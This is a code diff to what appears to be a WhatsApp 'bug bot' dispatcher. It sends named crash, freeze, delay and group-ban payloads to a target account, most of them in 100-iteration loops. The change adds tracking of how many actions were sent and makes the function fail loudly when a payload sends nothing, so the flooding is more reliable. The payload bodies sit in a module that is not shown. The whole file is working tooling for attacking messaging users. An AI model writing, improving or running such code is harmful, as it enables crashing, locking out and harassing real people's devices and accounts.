@@ -1,6 +1,5 @@
 const bugs = require('./bugs');
 const { sleep } = require('../utils/helper');
-const logger = require('../utils/logger');
 
 const SUPPORTED_PAYLOADS = [
   'hai',
@@ -15,14 +14,29 @@ const SUPPORTED_PAYLOADS = [
   'andro'
 ];
 
+function payloadCount(result) {
+  if (typeof result === 'number' && Number.isFinite(result)) return result;
+  if (result && Number.isFinite(result.count)) return result.count;
+  return 0;
+}
+
 async function sendBugPayload(sock, bug, targetJid) {
+  const summary = { bug, actions: 0, iterations: 0 };
+
+  const runOnce = async (fn) => {
+    const result = await fn();
+    summary.actions += payloadCount(result);
+    summary.iterations++;
+    return result;
+  };
+
   switch (bug) {
     case "hai":
-      await bugs.sendHai(sock, targetJid);
+      await runOnce(() => bugs.sendHai(sock, targetJid));
       break;
     case "crsh":
       // [SEMENTARA] Pakai efci; kembalikan ke crlNezFlow (50x loop) untuk versi asli.
-      await bugs.efci(sock, targetJid);
+      await runOnce(() => bugs.efci(sock, targetJid));
       break;
     // Versi asli crsh:
     // for (let i = 0; i < 50; i++) {
@@ -32,49 +46,49 @@ async function sendBugPayload(sock, bug, targetJid) {
     // break;
     case "invis":
       for (let i = 0; i < 100; i++) {
-        await bugs.hu2n7sh(sock, targetJid);
+        await runOnce(() => bugs.hu2n7sh(sock, targetJid));
         await sleep(100);
       }
       break;
     case "ban_group":
       for (let i = 0; i < 100; i++) {
-        await bugs.banngb1(sock, targetJid);
+        await runOnce(() => bugs.banngb1(sock, targetJid));
         await sleep(100);
-       }
+      }
       break;
     case "bannido":
       for (let i = 0; i < 100; i++) {
-        await bugs.groupBanss(sock, targetJid);
+        await runOnce(() => bugs.groupBanss(sock, targetJid));
         await sleep(100);
       }
       break;
     case "freeze":
       for (let i = 0; i < 100; i++) {
-        await bugs.rorrr(sock, targetJid);
+        await runOnce(() => bugs.rorrr(sock, targetJid));
         await sleep(100);
       }
       break;
     case "delay":
       for (let i = 0; i < 100; i++) {
-        await bugs.imagedelay(sock, targetJid);
+        await runOnce(() => bugs.imagedelay(sock, targetJid));
         await sleep(100);
       }
       break;
     case "crash":
       for (let i = 0; i < 100; i++) {
-        await bugs.ForceVideo(sock, targetJid);
+        await runOnce(() => bugs.ForceVideo(sock, targetJid));
         await sleep(100);
       }
       break;
     case "blank":
       for (let i = 0; i < 100; i++) {
-        await bugs.CosmicTr4sh(sock, targetJid);
+        await runOnce(() => bugs.CosmicTr4sh(sock, targetJid));
         await sleep(100);
       }
       break;
-   case "andro":
+    case "andro":
       for (let i = 0; i < 100; i++) {
-        await bugs.SelatanArea(sock, targetJid);
+        await runOnce(() => bugs.SelatanArea(sock, targetJid));
         await sleep(100);
       }
       break;
@@ -83,6 +97,12 @@ async function sendBugPayload(sock, bug, targetJid) {
       // Jangan diam-diam dianggap sukses: payload tak dikenal harus gagal jelas.
       throw new Error(`Payload tidak dikenal: '${bug}'`);
   }
+
+  if (summary.actions <= 0) {
+    throw new Error(`Payload '${bug}' tidak menghasilkan aksi terkirim`);
+  }
+
+  return summary;
 }
 
 module.exports = {
